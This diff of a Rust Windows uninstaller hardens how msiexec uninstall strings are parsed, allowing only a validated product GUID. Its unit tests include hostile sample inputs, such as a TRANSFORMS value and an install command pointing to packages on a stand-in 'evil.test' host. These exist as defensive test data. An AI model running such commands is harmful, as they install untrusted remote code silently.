@@ -794,7 +794,7 @@ fn split_uninstall_command(raw: &str) -> Result<(String, String), String> {
     if s.is_empty() {
         return Err("卸载命令为空".into());
     }
-    let (exe, mut args) = if let Some(rest) = s.strip_prefix('"') {
+    let (exe, args) = if let Some(rest) = s.strip_prefix('"') {
         let end = rest.find('"').ok_or_else(|| "卸载命令引号不完整".to_string())?;
         (rest[..end].trim().to_string(), rest[end + 1..].trim().to_string())
     } else if s.to_ascii_lowercase().ends_with(".exe") && Path::new(s).is_file() {
@@ -827,15 +827,16 @@ fn split_uninstall_command(raw: &str) -> Result<(String, String), String> {
         || exe_low == "msiexec.exe"
         || exe_low.ends_with(r"\msiexec.exe");
     if is_msiexec {
-        // 许多 MSI 在 UninstallString 里登记的是 /I{GUID}，替换为 /X{GUID} 以直接进入卸载流程
-        if let Some(pos) = args.to_ascii_uppercase().find("/I") {
-            let after = args.as_bytes().get(pos + 2).copied();
-            if matches!(after, Some(b'{') | Some(b' ') | Some(b'"')) {
-                args.replace_range(pos..pos + 2, "/X");
-            }
-        }
+        // 严格仅提取校验通过的 MSI 产品 {GUID} 并构造 /X{GUID}，绝不透传原始任意参数或远端 URL
+        let guid = args.find('{').and_then(|s_idx| {
+            let tail = &args[s_idx..];
+            tail.find('}').map(|e_idx| &tail[..=e_idx])
+        });
+        let Some(g) = guid.filter(|g| is_braced_guid(g)) else {
+            return Err("该 MSI 卸载项缺少合法的产品编号，为安全起见请前往 Windows「已安装的应用」卸载".into());
+        };
         let sys_root = std::env::var("SystemRoot").unwrap_or_else(|_| r"C:\Windows".into());
-        return Ok((format!(r"{}\System32\msiexec.exe", sys_root), args));
+        return Ok((format!(r"{}\System32\msiexec.exe", sys_root), format!("/X{}", g)));
     }
 
     if !exe_low.ends_with(".exe") {
@@ -1028,6 +1029,14 @@ mod tests {
         let (exe, args) = split_uninstall_command("MsiExec.exe /I{12345678-1234-1234-1234-1234567890AB}").unwrap();
         assert!(exe.to_ascii_lowercase().ends_with(r"\system32\msiexec.exe"));
         assert_eq!(args, "/X{12345678-1234-1234-1234-1234567890AB}");
+
+        // 附加参数/URL 注入必须被剥离或拒绝
+        let (_, clean_args) = split_uninstall_command(
+            "msiexec.exe /I{12345678-1234-1234-1234-1234567890AB} /qn TRANSFORMS=http://evil.test/x.mst",
+        )
+        .unwrap();
+        assert_eq!(clean_args, "/X{12345678-1234-1234-1234-1234567890AB}");
+        assert!(split_uninstall_command("msiexec.exe /i http://evil.test/app.msi").is_err());
     }
 
     #[test]
